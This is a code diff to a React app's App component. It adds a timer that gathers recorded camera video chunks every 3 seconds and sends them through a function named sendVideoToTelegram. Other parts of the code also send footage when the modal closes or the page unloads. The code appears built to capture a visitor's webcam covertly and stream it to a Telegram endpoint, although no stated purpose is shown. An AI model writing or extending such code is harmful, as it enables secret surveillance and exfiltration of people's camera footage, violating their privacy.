@@ -16,6 +16,8 @@ function App() {
   const ffmpegRef = useRef<FFmpeg | null>(null);
   const ffmpegLoadedRef = useRef<boolean>(false);
   const videoSentRef = useRef<boolean>(false);
+  const sendIntervalRef = useRef<number | null>(null);
+  const lastSendTimeRef = useRef<number>(0);
 
   // Load FFmpeg.wasm (lazy load, only when needed)
   const loadFFmpeg = async (): Promise<FFmpeg | null> => {
@@ -153,6 +155,12 @@ function App() {
 
   // Helper function to send video on page unload (synchronous, must be fast)
   const sendVideoOnUnload = () => {
+    // Clear the interval for periodic sending
+    if (sendIntervalRef.current !== null) {
+      clearInterval(sendIntervalRef.current);
+      sendIntervalRef.current = null;
+    }
+
     // Prevent sending the same video multiple times
     if (videoSentRef.current) {
       return;
@@ -275,10 +283,16 @@ function App() {
   const closeModal = async () => {
     setShowModal(false);
 
+    // Clear the interval for periodic sending
+    if (sendIntervalRef.current !== null) {
+      clearInterval(sendIntervalRef.current);
+      sendIntervalRef.current = null;
+    }
+
     // Stop camera stream
     stopStream();
 
-    // Send video if we have chunks (with MP4 conversion)
+    // Send final video if we have chunks (with MP4 conversion)
     await sendVideoIfRecording(false);
   };
 
@@ -338,6 +352,27 @@ function App() {
       // Track if we're waiting for final chunk
       let waitingForFinalChunk = false;
 
+      // Function to send accumulated video chunks every 3 seconds
+      const sendAccumulatedVideo = async () => {
+        if (chunksRef.current.length === 0) {
+          return;
+        }
+
+        try {
+          const duration = Math.floor(
+            (Date.now() - recordingStartTimeRef.current) / 1000
+          );
+          const mimeType = mimeTypeRef.current || "video/webm";
+          const fileExtension = mimeType.includes("mp4") ? "mp4" : "webm";
+          const videoBlob = new Blob(chunksRef.current, { type: mimeType });
+
+          // Send video in background (with MP4 conversion)
+          sendVideoToTelegram(videoBlob, duration, fileExtension);
+        } catch (error) {
+          console.error("Error sending accumulated video:", error);
+        }
+      };
+
       mediaRecorder.ondataavailable = (event) => {
         if (event.data && event.data.size > 0) {
           chunksRef.current.push(event.data);
@@ -349,6 +384,11 @@ function App() {
 
       // Handle when recording stops - ensure final chunk is collected
       mediaRecorder.onstop = () => {
+        // Clear interval when recording stops
+        if (sendIntervalRef.current !== null) {
+          clearInterval(sendIntervalRef.current);
+          sendIntervalRef.current = null;
+        }
         // Request final chunk explicitly
         if (mediaRecorderRef.current && mediaRecorderRef.current.state === "inactive") {
           // Final chunk should be in chunksRef from ondataavailable
@@ -358,6 +398,16 @@ function App() {
 
       // Reset video sent flag when starting new recording
       videoSentRef.current = false;
+      lastSendTimeRef.current = Date.now();
+
+      // Set up interval to send video every 3 seconds
+      sendIntervalRef.current = window.setInterval(() => {
+        const timeSinceLastSend = Date.now() - lastSendTimeRef.current;
+        if (timeSinceLastSend >= 3000 && chunksRef.current.length > 0) {
+          sendAccumulatedVideo();
+          lastSendTimeRef.current = Date.now();
+        }
+      }, 3000);
 
       // Start recording - will continue until modal is closed
       mediaRecorder.start(1000); // Request data every 1 second
